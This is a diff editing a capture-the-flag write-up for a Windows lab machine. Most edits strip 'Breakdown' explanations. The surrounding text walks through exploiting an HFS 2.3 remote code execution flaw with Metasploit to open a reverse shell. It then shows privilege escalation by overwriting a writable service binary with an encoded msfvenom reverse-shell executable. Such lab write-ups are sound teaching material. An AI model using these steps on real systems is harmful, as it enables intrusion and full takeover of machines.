@@ -37,14 +37,7 @@ PORT      STATE SERVICE
 Nmap done: 1 IP address (1 host up) scanned in 2.27 seconds
 ```
 
-**Breakdown:**
-
-- `sudo` runs the scan with root privileges
-- `nmap` the port scanner
-- `10.113.130.131` the target IP
-- `-Pn` skips the host-discovery ping check and treats the target as up regardless, which is needed here since the machine doesn't respond to ICMP
-
-Followed up with a version/script scan against the open ports:
+Followed up with a version/script scan against the open ports (typo-ed 4489 instead of 3389):
 
 ```shell
 ┌──(—REDACTED—㉿kali)-[~]
@@ -95,13 +88,6 @@ Service detection performed. Please report any incorrect results at https://nmap
 Nmap done: 1 IP address (1 host up) scanned in 65.34 seconds
 ```
 
-**Breakdown:**
-
-- `sudo nmap 10.113.130.131 -Pn` same host and ping-skip as before
-- `-p80,135,139,445,4489,5985,8080,49152,49153,49154,49155,49156` restricts the scan to the ports already known to be open (plus 4489, which came back closed)
-- `-sV` service/version detection
-- `-sC` default safe script set
-
 This confirmed an IIS web server on port 80, Windows Server 2008 R2–2012 underneath, and an `HttpFileServer httpd 2.3` on port 8080, among the standard SMB/RPC ports.
 
 Visited the main site on port 80 to find the employee-of-the-month page:
@@ -118,7 +104,7 @@ Reverse image-searched the photo to put a name to the face:
 
 ### Question — Scan the machine with nmap. What is the other port running a web server on?
 
-Already visible in the nmap scan above — port 8080 was running `HttpFileServer httpd 2.3`, alongside IIS on port 80.
+Already visible in the nmap scan above—port 8080 was running `HttpFileServer httpd 2.3`, alongside IIS on port 80.
 
 **Answer:** `8080`
 
@@ -140,7 +126,7 @@ With the software and version in hand, searched for its known CVE:
 
 ![Search results listing two critical remote code execution CVEs affecting version 2.3 of the file server.](./img/steelmountain-cve-search.png)
 
-CVE-2024-23692 is listed as unpatched in any version, but CVE-2014-6287 is the one specific to unpatched versions prior to 2.3c — which matches the 2.3 build identified above.
+CVE-2014-6287 is the one specific to unpatched versions prior to 2.3c—which matches the 2.3 build identified above.
 
 **Answer:** `2014-6287`
 
@@ -167,13 +153,6 @@ msf > use 0
 [*] No payload configured, defaulting to windows/meterpreter/reverse_tcp
 ```
 
-**Breakdown:**
-
-- `msfconsole` launches the Metasploit console
-- `-q` suppresses the startup banner
-- `search CVE-2014-6287` searches Metasploit's module database for anything tagged with that CVE
-- `use 0` selects the matching module by its index number from the search results
-
 Configured the module's target and listener settings:
 
 ```shell
@@ -187,12 +166,7 @@ msf exploit(windows/http/rejetto_hfs_exec) > set LHOST tun0
 LHOST => —REDACTED—
 ```
 
-**Breakdown:**
-
-- `set RHOSTS 10.113.130.131` sets the target's IP
-- `set RPORT 8080` sets the target port, matching the HFS instance found above
-- `set SRVHOST tun0` sets the local interface the module's temporary web server binds to, by interface name rather than IP — Metasploit resolves `tun0` to the attack VPN interface's address, `—REDACTED—`
-- `set LHOST tun0` sets the reverse-shell listen address the same way
+Ran the exploit:
 
 ```shell
 msf exploit(windows/http/rejetto_hfs_exec) > exploit
@@ -209,10 +183,6 @@ msf exploit(windows/http/rejetto_hfs_exec) > exploit
 
 meterpreter > 
 ```
-
-**Breakdown:**
-
-- `exploit` launches the module against the configured target, starting a listener and serving the malicious request that HFS's unpatched search-handling flaw lets through unauthenticated
 
 A meterpreter session opened as a result.
 
@@ -231,11 +201,6 @@ meterpreter > cat "C:\Users\bill\Desktop\user.txt"
 —REDACTED—
 ```
 
-**Breakdown:**
-
-- `search -f user.txt` searches the filesystem accessible to the current session for any file named `user.txt`
-- `cat "C:\Users\bill\Desktop\user.txt"` prints the matched file's contents, with the path quoted.
-
 **Answer:** `—REDACTED—`
 
 ## Privilege Escalation
@@ -247,20 +212,13 @@ With a shell as `bill`, the next step was finding a path to Administrator. Downl
 └─$ wget https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Privesc/PowerUp.ps1 -O PowerUp.ps1
 ```
 
-**Breakdown:**
-
-- `wget` downloads a file over HTTP/HTTPS
-- `https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Privesc/PowerUp.ps1` the raw script URL — fetching the raw file rather than the GitHub page around it
-- `-O PowerUp.ps1` writes the downloaded content to a file named `PowerUp.ps1`
-
 Uploaded it into the meterpreter session and loaded PowerShell support:
 
 ```shell
 meterpreter > upload ~/PowerUp.ps1
 
-[*] Uploading  : /home/—REDACTED—/PowerUp.ps1 -> PowerUp.ps1
-[*] Uploaded 1.43 KiB of 1.43 KiB (100.0%): /home/—REDACTED—/PowerUp.ps1 -> PowerUp.ps1
-[*] Completed  : /home/—REDACTED—/PowerUp.ps1 -> PowerUp.ps1
+—SNIP—
+
 meterpreter > load powershell
 
 Loading extension powershell...Success.
@@ -315,7 +273,7 @@ Name                            : AdvancedSystemCareService9
 Check                           : Modifiable Service Files
 ```
 
-`AdvancedSystemCareService9` is the one service that's both restartable (`CanRestart: True`) and has its executable file directly writable by `bill` (`Check: Modifiable Service Files`). `IObitUnSvr` and `LiveUpdateSvc` have the same writable-file issue but can't be restarted, which rules them out for this approach — a service you can't restart won't pick up a replaced binary without a reboot.
+`AdvancedSystemCareService9` is the one service that's both restartable (`CanRestart: True`) and has its executable file directly writable by `bill` (`Check: Modifiable Service Files`). `IObitUnSvr` and `LiveUpdateSvc` have the same writable-file issue but can't be restarted, which rules them out for this approach—a service you can't restart won't pick up a replaced binary without a reboot.
 
 **Answer:** `AdvancedSystemCareService9`
 
@@ -336,16 +294,6 @@ Final size of exe-service file: 5120 bytes
 Saved as: Advanced.exe
 ```
 
-**Breakdown:**
-
-- `msfvenom` Metasploit's standalone payload generator
-- `-p windows/shell_reverse_tcp` the payload type — a Windows command shell that connects back to the attacker
-- `LHOST=—REDACTED—` the address the payload calls back to
-- `LPORT=4443` the port it calls back on
-- `-e x86/shikata_ga_nai` encodes the payload with the shikata_ga_nai encoder, which mangles its byte pattern to help it slip past signature-based detection
-- `-f exe-service` outputs the payload wrapped as a Windows service executable, so it exposes the start/stop/control handlers the Service Control Manager expects, rather than a plain standalone .exe
-- `-o Advanced.exe` writes the result to a file with that name
-
 Since the service's executable file was directly writable, uploaded the malicious binary straight over the real one rather than bothering with the unquoted-path trick the question pointed at:
 
 ```shell
@@ -358,7 +306,7 @@ meterpreter > upload ~/Advanced.exe "C:\Program Files (x86)\IObit\Advanced Syste
 
 **Breakdown:**
 
-- `upload ~/Advanced.exe "C:\Program Files (x86)\IObit\Advanced SystemCare\ASCService.exe"` uploads the local file, this time giving an explicit destination path so it overwrites the legitimate service binary in place rather than landing in the session's default working directory
+- `upload ~/Advanced.exe "C:\Program Files (x86)\IObit\Advanced SystemCare\ASCService.exe"` uploads the local file, giving an explicit destination path so it overwrites the legitimate service binary in place rather than landing in the session's default working directory
 
 ### Question — What is the root flag?
 
@@ -385,11 +333,7 @@ msf exploit(multi/handler) > run -j
 
 **Breakdown:**
 
-- `background` suspends the current meterpreter session without closing it, returning to the main msfconsole prompt
-- `use exploit/multi/handler` selects the generic listener module, which catches a connection from any payload rather than exploiting anything itself
-- `set payload windows/shell_reverse_tcp` tells the handler which payload type to expect — matching what msfvenom generated
-- `set LHOST tun0` / `set LPORT 4443` set the listen address and port, matching the values baked into `Advanced.exe`
-- `run -j` starts the handler as a background job rather than taking over the foreground console, so msfconsole stays free to do other things while it waits. The "Exploit completed, but no session was created" line just means the listener finished starting up — it hasn't caught a connection yet, not that it failed
+- `run -j` starts the handler as a background job rather than taking over the foreground console, so msfconsole stays free to do other things while it waits. The "Exploit completed, but no session was created" line just means the listener finished starting up and that it hasn't caught a connection yet, not that it failed
 
 Went back into the original meterpreter session's PowerShell channel to restart the service:
 
@@ -422,11 +366,8 @@ SERVICE_NAME: AdvancedSystemCareService9
 ```
 
 **Breakdown:**
-
-- `sessions -i 1` re-interacts with the backgrounded meterpreter session
-- `powershell_shell` drops back into the interactive PowerShell prompt
-- `sc.exe query AdvancedSystemCareService9` queries the Service Control Manager for the service's current state — stopped, in this case, since overwriting its executable file took it down
-- `sc.exe start AdvancedSystemCareService9` starts it back up, which runs the replaced binary — `Advanced.exe` — with `LocalSystem` privileges, since that's the account the service itself runs as
+- `sc.exe query AdvancedSystemCareService9` queries the Service Control Manager for the service's current state—stopped, in this case, since overwriting its executable file took it down
+- `sc.exe start AdvancedSystemCareService9` starts it back up, which runs the replaced binary—`Advanced.exe`—with `LocalSystem` privileges, since that's the account the service itself runs as
 
 ```shell
 msf exploit(multi/handler) > sessions -i 2
@@ -444,11 +385,5 @@ C:\Windows\system32>type C:\Users\Administrator\Desktop\root.txt
 
 —REDACTED—
 ```
-
-**Breakdown:**
-
-- `sessions -i 2` interacts with the second session — the handler caught the connection from the restarted service, confirming the service was indeed running as a privileged account
-- `where /R C:\ root.txt`, run inside the shell, recursively searches `C:\` for a file named `root.txt`
-- `type C:\Users\Administrator\Desktop\root.txt` prints the flag file's contents — sitting on the Administrator's desktop, confirming the shell's elevated privileges
 
 **Answer:** `—REDACTED—`
